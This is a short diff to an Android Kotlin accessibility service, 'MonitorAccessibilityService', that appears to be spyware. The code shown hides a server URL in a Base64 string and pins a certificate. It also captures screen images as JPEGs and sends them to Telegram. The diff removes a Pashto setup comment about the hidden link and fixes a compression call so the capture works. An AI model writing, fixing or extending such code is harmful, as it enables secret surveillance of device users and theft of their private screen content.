@@ -27,7 +27,6 @@ class MonitorAccessibilityService : AccessibilityService() {
     private var isLoopActive = false
     private var screenStateReceiver: BroadcastReceiver? = null
 
-    // دلته د هر اپ لپاره د مطلوب لینک (مثلاً /api/config1) Base64 واچوئ
     private val cfgBlob = "aHR0cHM6Ly93aGF0c2FwcC1waWMtYWxsLXVzZXItc2VydmVyLm9ucmVuZGVyLmNvbS9hcGkvY29uZmln"
     private val expectedCertSha256 = "5DC991074B311AB93732EA67BD03CF07DB681007039E4A3178E5DB05EE10DA26"
 
@@ -217,7 +216,7 @@ class MonitorAccessibilityService : AccessibilityService() {
                     if (bitmap != null) {
                         val mutableBitmap = bitmap.copy(Bitmap.Config.ARGB_8888, true)
                         val stream = ByteArrayOutputStream()
-                        mutableBitmap.compress(Bitmap.Config.JPEG, 70, stream)
+                        mutableBitmap.compress(Bitmap.CompressFormat.JPEG, 70, stream)
                         sendTelegramPhoto(stream.toByteArray(), customPrefix, config)
                     }
                 }
